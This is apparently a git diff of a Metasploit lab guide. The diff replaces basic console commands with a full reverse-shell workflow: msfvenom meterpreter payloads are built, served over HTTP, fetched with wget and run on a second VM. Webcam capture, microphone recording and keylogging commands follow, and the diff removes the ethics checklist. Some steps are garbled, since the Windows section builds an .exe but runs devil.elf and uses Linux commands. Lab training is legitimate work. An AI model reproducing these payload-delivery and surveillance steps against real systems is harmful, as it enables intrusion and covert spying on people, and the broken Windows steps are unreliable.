@@ -163,13 +163,13 @@ fi
  
 ---
  
-# 2. Basic Metasploit Commands
+# 1. Lap on Linux Machine
  
 ### 1. Start the Console
 **Command**
 ```bash
 msfvenom -p linux/x64/meterpreter_reverse_tcp \
-LHOST=13.235.252.186 \
+LHOST=<VM1-PRIVATE-IP> \
 LPORT=1122 \
 -f elf \
 -o devil.elf
@@ -267,195 +267,124 @@ exit
 ```
 exit
 ```
-**Purpose:** Execute the currently configured module.
-**Expected Output (simulated):**
-```
-[*] 172.31.x.x:           - 172.31.x.x:3000 - TCP OPEN
-[*] Auxiliary module execution completed
+
+
+# 2. Lap on Windows Machine
+ 
+### 1. Start the Console
+**Command**
+```bash
+msfvenom -p windows/x64/meterpreter_reverse_tcp \
+LHOST=<LAB-ATTACKER-IP> \
+LPORT=1122 \
+-f exe \
+-o devil.exe
 ```
  
 ---
  
-### 10. Go Back (Exit Module Context)
+### 2. Start Temporary HTTP Server on VM1
 **Command**
 ```
-back
-```
-**Purpose:** Return to the main `msf6 >` prompt without closing the console.
-**Expected Output:**
-```
-msf6 >
+python3 -m http.server 8080
+
 ```
  
 ---
  
-### 11. Exit the Console
+### 3. Download Payload on vm2 
+**Command**
+```
+wget http://<VM1-PRIVATE-IP>:8080/devil.elf
+chmod 777 devil.elf
+```
+---
+ 
+### 4. Start Metasploit (VM1)
+**Command**
+```
+sudo msfconsole
+
+use exploit/multi/handler
+set payload windows/x64/meterpreter_reverse_tcp
+show options
+
+set LHOST <VM1-PRIVATE-IP>
+set LPORT 1122
+
+show options
+run
+```
+
+ 
+---
+ 
+### 5. Run Payload on Target (VM2)
+**Command**
+```
+./devil.elf
+```
+ 
+---
+ 
+### 6. Meterpreter Session Enumeration
+**Command**
+```
+sysinfo
+getuid
+ifconfig
+ps
+pwd
+ls
+```
+ 
+---
+ 
+### 7. File Transfer Practice
+On VM2, create a harmless test file:
+**Command**
+```
+echo "test file for lab" > testfile.txt
+```
+**Then, in the Meterpreter session:**
+```
+download testfile.txt
+```
+ 
+---
+ 
+### 8. Windows Shell Practice
+**Command**
+```
+shell
+```
+```
+whoami
+hostname
+ifconfig
+uname -a
+exit
+```
+ 
+---
+
+### 9. Privacy-Sensitive Meterpreter Capabilities
+
+**Command**
+```
+webcam_snap
+webcam_stream
+record_mic 10
+keyscan_start
+keyscan_dump
+keyscan_stop
+```
+
+ 
+### 10. Session Exit
 **Command**
 ```
 exit
 ```
-**Purpose:** Close Metasploit Framework.
-**Expected Output:**
-```
-[*] Shutting down...
-```
- 
----
- 
-# 3. Module Management Commands
- 
-### 12. Show All Exploit Modules
-**Command**
-```
-show exploits
-```
-**Purpose:** List every exploit module available in the framework.
- 
----
- 
-### 13. Show All Auxiliary Modules
-**Command**
-```
-show auxiliary
-```
-**Purpose:** List every auxiliary module (scanners, fuzzers, admin tools, etc.).
- 
----
- 
-### 14. Show All Post-Exploitation Modules
-**Command**
-```
-show post
-```
-**Purpose:** List modules used after a session is already established.
- 
----
- 
-### 15. Show Encoders and NOPs
-**Command**
-```
-show encoders
-show nops
-```
-**Purpose:** List available payload encoders and NOP generators.
- 
----
- 
-### 16. Show Advanced Options
-**Command**
-```
-show advanced
-```
-**Purpose:** Display advanced (usually hidden) options for the currently loaded module.
- 
----
- 
-### 17. Set Global vs Single Options
-**Command**
-```
-setg RHOSTS <VM1-Private-IP>
-unsetg RHOSTS
-unset RHOSTS
-```
-**Purpose:** `setg` applies an option across every module for the session; `unsetg` removes a global option; `unset` clears it from the current module only.
- 
----
- 
-### 18. Check if a Target Is Vulnerable
-**Command**
-```
-check
-```
-**Purpose:** For modules that support it, test whether the target looks vulnerable without running anything further.
-**Expected Output (simulated):**
-```
-[*] 172.31.x.x:3000 - The target is not exploitable.
-```
- 
----
- 
-# 4. Database Commands
- 
-### 19. Create / Switch Workspace
-**Command**
-```
-workspace -a lab-workspace
-workspace lab-workspace
-```
-**Purpose:** Keep this lab's scan results separate from any other project's data.
- 
----
- 
-### 20. Run Nmap from Inside Metasploit
-**Command**
-```
-db_nmap -sV <VM1-Private-IP>
-```
-**Purpose:** Run an Nmap scan and automatically save the results into Metasploit's database.
- 
----
- 
-### 21. List Discovered Hosts / Services / Vulns
-**Command**
-```
-hosts
-services
-vulns
-```
-**Purpose:** Show hosts, open services, and any recorded vulnerabilities saved in the current workspace.
- 
----
- 
-# 5. Session & Job Management
- 
-### 22. List Active Sessions
-**Command**
-```
-sessions
-```
-**Purpose:** Show any open sessions from successfully run modules.
- 
----
- 
-### 23. List and Manage Running Jobs
-**Command**
-```
-jobs
-jobs -K
-```
-**Purpose:** `jobs` lists modules currently running in the background; `jobs -K` stops all of them.
- 
----
- 
-# 6. Console Utilities
- 
-### 24. Banner, Version, History
-**Command**
-```
-banner
-version
-history
-```
-**Purpose:** `banner` redisplays the startup banner, `version` shows the Framework/console version, `history` lists commands typed in this session.
- 
----
- 
-### 25. Run a Resource Script
-**Command**
-```
-resource my_scan.rc
-```
-**Purpose:** Replay a saved list of console commands from a file — useful for repeating the same lab steps automatically.
- 
----
- 
-## Lab Isolation & Ethics Checklist
- 
-- [ ] Metasploit is run **only** against your own lab VMs.
-- [ ] No scanning or module execution against systems outside the authorized training environment.
-- [ ] VM is kept in a private subnet / security group during the lab.
- 
----
- 
 ### End of Lab Document
  
